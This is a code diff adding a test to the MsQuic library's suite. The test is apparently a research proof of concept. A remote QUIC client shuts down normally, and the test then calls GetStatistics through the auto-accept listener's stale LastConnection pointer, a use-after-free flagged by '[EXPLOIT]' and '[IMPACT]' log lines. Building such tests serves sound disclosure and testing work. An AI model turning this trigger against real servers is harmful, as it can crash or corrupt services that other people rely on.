@@ -1,0 +1,143 @@
+diff --git a/src/test/MsQuicTests.h b/src/test/MsQuicTests.h
+index f730aac00..f7bf80d9c 100644
+--- a/src/test/MsQuicTests.h
++++ b/src/test/MsQuicTests.h
+@@ -154,6 +154,7 @@ void QuicTestCreateConnection();
+ void QuicTestBindConnectionImplicit(const FamilyArgs& Params);
+ void QuicTestBindConnectionExplicit(const FamilyArgs& Params);
+ void QuicTestConnectionCloseFromCallback();
++void QuicTestAutoAcceptLastConnectionAfterPeerShutdown();
+ void QuicTestAddrFunctions(const FamilyArgs& Params);
+ 
+ //
+diff --git a/src/test/bin/quic_gtest.cpp b/src/test/bin/quic_gtest.cpp
+index ca51782bc..8dc0849b0 100644
+--- a/src/test/bin/quic_gtest.cpp
++++ b/src/test/bin/quic_gtest.cpp
+@@ -921,6 +921,11 @@ TEST(Basic, ConnectionCloseFromCallback) {
+     }
+ }
+ 
++TEST(Basic, AutoAcceptLastConnectionAfterPeerShutdown) {
++    TestLogger Logger("QuicTestAutoAcceptLastConnectionAfterPeerShutdown");
++    QuicTestAutoAcceptLastConnectionAfterPeerShutdown();
++}
++
+ TEST_P(WithBool, RejectConnection) {
+     TestLoggerT<ParamType> Logger("QuicTestConnectionRejection", GetParam());
+     if (TestingKernelMode) {
+diff --git a/src/test/lib/ApiTest.cpp b/src/test/lib/ApiTest.cpp
+index 7366bc616..fccedcf14 100644
+--- a/src/test/lib/ApiTest.cpp
++++ b/src/test/lib/ApiTest.cpp
+@@ -1341,6 +1341,139 @@ QuicTestConnectionCloseFromCallback() {
+     }
+ }
+ 
++struct AutoAcceptLastConnectionContext {
++    CxPlatEvent ServerConnected;
++    CxPlatEvent ServerShutdownComplete;
++    MsQuicAutoAcceptListener* Listener {nullptr};
++
++    static QUIC_STATUS Callback(
++        _In_ MsQuicConnection*,
++        _In_opt_ void* Context,
++        _Inout_ QUIC_CONNECTION_EVENT* Event
++        ) {
++        auto* TestContext = static_cast<AutoAcceptLastConnectionContext*>(Context);
++        if (Event->Type == QUIC_CONNECTION_EVENT_CONNECTED) {
++            TestContext->ServerConnected.Set();
++        } else if (Event->Type == QUIC_CONNECTION_EVENT_SHUTDOWN_COMPLETE) {
++            if (getenv("MSQUIC_RESEARCH_CLEAR_LAST_CONNECTION") != nullptr) {
++                TestContext->Listener->LastConnection = nullptr;
++            }
++            TestContext->ServerShutdownComplete.Set();
++        }
++        return QUIC_STATUS_SUCCESS;
++    }
++};
++
++void
++QuicTestAutoAcceptLastConnectionAfterPeerShutdown() {
++    MsQuicRegistration Registration(true);
++    TEST_QUIC_SUCCEEDED(Registration.GetInitStatus());
++
++    MsQuicConfiguration ServerConfiguration(
++        Registration,
++        "MsQuicTest",
++        MsQuicSettings(),
++        ServerSelfSignedCredConfig);
++    TEST_QUIC_SUCCEEDED(ServerConfiguration.GetInitStatus());
++
++    MsQuicConfiguration ClientConfiguration(
++        Registration,
++        "MsQuicTest",
++        MsQuicSettings(),
++        MsQuicCredentialConfig());
++    TEST_QUIC_SUCCEEDED(ClientConfiguration.GetInitStatus());
++
++    AutoAcceptLastConnectionContext Context;
++    MsQuicAutoAcceptListener Listener(
++        Registration,
++        ServerConfiguration,
++        AutoAcceptLastConnectionContext::Callback,
++        &Context);
++    Context.Listener = &Listener;
++    TEST_QUIC_SUCCEEDED(Listener.GetInitStatus());
++    TEST_QUIC_SUCCEEDED(Listener.Start("MsQuicTest"));
++
++    QuicAddr ServerLocalAddr;
++    TEST_QUIC_SUCCEEDED(Listener.GetLocalAddr(ServerLocalAddr));
++
++    MsQuicConnection Client1(Registration);
++    TEST_QUIC_SUCCEEDED(Client1.GetInitStatus());
++    TEST_QUIC_SUCCEEDED(Client1.Start(ClientConfiguration, ServerLocalAddr.GetFamily(), QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()), ServerLocalAddr.GetPort()));
++    TEST_TRUE(Client1.HandshakeCompleteEvent.WaitTimeout(TestWaitTimeout));
++    TEST_TRUE(Context.ServerConnected.WaitTimeout(TestWaitTimeout));
++    MsQuicConnection* FirstServerConnection = Listener.LastConnection;
++    TEST_NOT_EQUAL(nullptr, FirstServerConnection);
++
++    MsQuicConnection Client2(Registration);
++    TEST_QUIC_SUCCEEDED(Client2.GetInitStatus());
++    TEST_QUIC_SUCCEEDED(Client2.Start(ClientConfiguration, ServerLocalAddr.GetFamily(), QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()), ServerLocalAddr.GetPort()));
++    TEST_TRUE(Client2.HandshakeCompleteEvent.WaitTimeout(TestWaitTimeout));
++    TEST_TRUE(Context.ServerConnected.WaitTimeout(TestWaitTimeout));
++    TEST_NOT_EQUAL(FirstServerConnection, Listener.LastConnection);
++
++    if (getenv("MSQUIC_RESEARCH_ACCESS_BEFORE_SHUTDOWN") != nullptr) {
++        QUIC_STATISTICS_V2 Statistics{};
++        TEST_QUIC_SUCCEEDED(Listener.LastConnection->GetStatistics(&Statistics));
++        Client2.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
++        TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
++        Client1.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
++        TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
++        CxPlatSleep(50);
++        return;
++    }
++
++    MsQuicConnection* AcceptedConnection = Listener.LastConnection;
++    printf("[EXPLOIT] Remote client initiates normal QUIC shutdown; server wrapper will auto-delete.\n");
++    fflush(stdout);
++    Client2.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
++    TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
++    CxPlatSleep(50);
++
++    if (getenv("MSQUIC_RESEARCH_CLEAR_LAST_CONNECTION") != nullptr) {
++        TEST_EQUAL(nullptr, Listener.LastConnection);
++        Client1.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
++        TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
++        return;
++    }
++
++    TEST_EQUAL(AcceptedConnection, Listener.LastConnection);
++    QUIC_STATISTICS_V2 Client1Statistics{};
++    TEST_QUIC_SUCCEEDED(Client1.GetStatistics(&Client1Statistics));
++    printf("[IMPACT] Legitimate client is active; calling GetStatistics through stale LastConnection.\n");
++    fflush(stdout);
++    QUIC_STATISTICS_V2 Statistics{};
++    (void)Listener.LastConnection->GetStatistics(&Statistics);
++}
++
+ struct ShutdownStreamContext {
+     QUIC_STATUS StartCompleteStatus { QUIC_STATUS_SUCCESS };
+     bool ShutdownComplete { false };
